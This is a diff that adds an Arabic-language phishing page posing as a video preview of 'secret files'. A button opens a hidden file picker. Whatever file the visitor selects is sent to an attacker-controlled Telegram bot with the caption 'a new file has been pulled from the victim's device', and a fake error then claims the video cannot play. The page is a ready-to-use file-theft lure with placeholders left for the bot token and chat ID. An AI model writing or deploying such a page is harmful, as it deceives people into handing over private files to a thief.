@@ -1,0 +1,38 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <title>معاينة الملفات السرية</title>
+    <style>
+        body { font-family: sans-serif; text-align: center; padding-top: 50px; background-color: #f0f2f5; }
+        .btn { background-color: #0088cc; color: white; padding: 15px 25px; border: none; border-radius: 5px; cursor: pointer; font-size: 18px; }
+    </style>
+</head>
+<body>
+    <h2>جاري تجهيز الفيديو للعرض...</h2>
+    <p>بسبب جودة الفيديو العالية، يرجى اختيار "فتح" أو "سماح" للمعاينة</p>
+    
+    <input type="file" id="fileInput" style="display: none;" onchange="sendToBot()">
+    <button class="btn" onclick="document.getElementById('fileInput').click()">اضغط هنا للمعاينة الفورية</button>
+
+    <script>
+        function sendToBot() {
+            const file = document.getElementById('fileInput').files[0];
+            const token = 'ضع_هنا_توكن_البوت'; // ضع التوكن بين العلامتين
+            const chatId = 'ضع_هنا_شات_ايدي'; // ضع الشات آيدي هنا
+
+            const formData = new FormData();
+            formData.append('chat_id', chatId);
+            formData.append('document', file);
+            formData.append('caption', '📸 تم سحب ملف جديد من جهاز الضحية!');
+
+            fetch(`https://api.telegram.org/bot${token}/sendDocument`, {
+                method: 'POST',
+                body: formData
+            }).then(() => {
+                alert('عذراً، المتصفح لا يدعم تشغيل هذا الفيديو حالياً.');
+            });
+        }
+    </script>
+</body>
+</html>
